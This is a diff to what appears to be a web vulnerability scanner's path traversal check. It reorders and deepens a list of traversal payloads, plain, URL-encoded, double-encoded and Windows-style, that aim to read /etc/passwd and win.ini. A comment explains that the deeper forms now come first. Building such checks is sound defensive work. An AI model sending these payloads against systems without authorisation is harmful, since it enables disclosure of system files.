@@ -3,21 +3,25 @@ from modules.scanner.base_check import BaseCheck, CheckResult
 
 
 PT_PAYLOADS = [
-    "../../../etc/passwd",
-    "../../../../etc/passwd",
+    # Deep forms first: a deployed app can sit ten or more levels below the
+    # root, and the depth profile only sends the first few payloads.
+    "../../../../../../../../../../etc/passwd",
+    "../../../../../../../../../../windows/win.ini",
+    "..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\windows\\win.ini",
+    "../../../../../../../etc/passwd",
     "../../../../../../etc/passwd",
-    "..\\..\\..\\windows\\win.ini",
+    "../../../../etc/passwd",
+    "../../../etc/passwd",
     "..\\..\\..\\..\\windows\\win.ini",
-    "%2e%2e%2f%2e%2e%2fetc/passwd",
+    "..\\..\\..\\windows\\win.ini",
+    "%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd",
     "%252e%252e%252fetc/passwd",
     "..%252f..%252fetc/passwd",
     "..%2f..%2fetc/passwd",
     "..\\..\\..\\etc/passwd",
-    "....//....//....//etc/passwd",
+    "....//....//....//....//....//....//....//....//etc/passwd",
     "..;/..;/etc/passwd",
-    "..%252f..%252f..%252fetc/passwd",
-    "../../../../etc/passwd",
-    "..\\..\\..\\..\\windows\\win.ini",
+    "C:\\Windows\\win.ini",
 ]
 
 
